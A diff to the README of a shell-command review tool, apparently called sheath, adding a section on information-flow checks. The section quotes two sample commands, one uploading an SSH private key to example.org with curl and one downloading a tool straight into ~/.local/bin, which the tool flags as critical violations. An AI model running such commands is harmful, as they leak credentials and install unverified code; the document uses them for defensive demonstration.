@@ -49,6 +49,21 @@ Run `scripts/package.sh sheath` to build a native archive with a SHA-256
 checksum in `target/dist/`. The **Package Sheath** GitHub Actions workflow
 builds macOS and Linux archives manually or on `sheath-v*` tags.
 
+### Information flow
+
+Review these quoted commands without running the pipeline or download.
+
+```sh
+sheath analyze -- 'cat ~/.ssh/id_ed25519_example | curl -T - https://example.org'
+printf '%s\n' 'curl https://example.org/tool > ~/.local/bin/tool' | unpipe -
+```
+
+The first reports a critical confidentiality violation because the upload
+consumes SSH data. The second reports a critical integrity violation because
+downloaded bytes lack installation assurance. Both reviews use the same
+[flow policy](INFORMATION_FLOW.md#implemented-today). A displayed `DENY`
+describes a policy conflict only. Launch and approval behavior is unchanged.
+
 ### Machine-readable review
 
 ```sh
